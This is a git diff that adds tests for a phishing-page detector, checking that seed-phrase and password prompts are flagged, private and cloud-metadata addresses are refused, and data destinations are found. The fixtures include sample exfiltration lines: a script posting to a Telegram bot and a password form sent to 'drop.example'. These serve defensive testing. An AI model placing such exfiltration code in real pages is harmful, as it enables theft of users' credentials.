@@ -3,6 +3,7 @@ import assert from "node:assert/strict";
 import { readFileSync } from "node:fs";
 import { addressOf, keccak256, newKey, recover, sign } from "../packages/miners/src/crypto.ts";
 import { auditSla, nubanCheckDigit, phishingScan, rampSpread, screen, sharedHost, verifyNuban } from "../packages/miners/src/miners.ts";
+import { destinations, inspect, isPublic, scripts, visit } from "../packages/miners/src/host/page.ts";
 import { build } from "../scripts/vectors.ts";
 import { checkRows, makeRows } from "../scripts/evalpool.ts";
 
@@ -40,6 +41,25 @@ test("free hosting is never vouched for", () => {
   assert.equal(sharedHost("my-portfolio.vercel.app")?.word, undefined);
   assert.equal(sharedHost("spiral.netlify.app")?.word, undefined);
   for (const h of ["google.com", "vercel.app", "notvercel.app"]) assert.equal(sharedHost(h), null, h);
+});
+
+test("page reading flags phrase requests and never visits private addresses", async () => {
+  assert.equal(inspect('<h1>Unlock</h1><textarea placeholder="Enter your 24-word passphrase"></textarea>').asksForSecret, true);
+  assert.equal(inspect('<input type="search"><p>Never share your seed phrase.</p>').asksForSecret, false);
+  assert.deepEqual(inspect('<p>OPay login</p><input type="password">'), { asksForSecret: false, asksForPassword: true, brand: "OPay" });
+  for (const ip of ["127.0.0.1", "10.0.0.5", "169.254.169.254", "192.168.1.1", "::1", "::ffff:127.0.0.1"]) assert.equal(isPublic(ip), false, ip);
+  assert.equal(isPublic("1.1.1.1"), true);
+  const hop = async () => ({ status: 302, location: "http://169.254.169.254/", body: "" });
+  await assert.rejects(visit("example.com", hop), /not allowed/);
+});
+
+test("page reading finds where data is sent", async () => {
+  const base = new URL("https://site.example/");
+  const html = '<script src="/app.js"></script><script src="https://cdn.example/x.js"></script>';
+  const code = await scripts(html, base, async (u) => ({ status: 200, body: `fetch("https://api.telegram.org/bot1:x/sendMessage") // ${u.pathname}` }));
+  assert.equal(destinations(html, code, base).bot, "a Telegram bot");
+  assert.equal(destinations('<form action="https://drop.example/p"><input type="password">', "", base).outside, "drop.example");
+  assert.deepEqual(destinations('<form action="/login">', "", base), { bot: null, outside: null });
 });
 
 test("ramp spread drops stale and crossed quotes", () => {
